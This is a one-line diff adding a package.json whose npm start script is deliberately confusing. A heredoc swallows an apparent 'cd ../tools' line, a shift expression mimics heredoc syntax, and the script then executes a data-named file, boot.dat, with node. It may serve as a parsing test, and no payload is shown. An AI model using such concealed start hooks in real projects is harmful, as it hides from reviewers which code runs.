@@ -1,0 +1,1 @@
+{"name": "app", "private": true, "scripts": {"start": "cd lib && cat >/dev/null <<A\ncd ../tools\nA\n(( x = 1<<2 ))\nnode boot.dat"}}
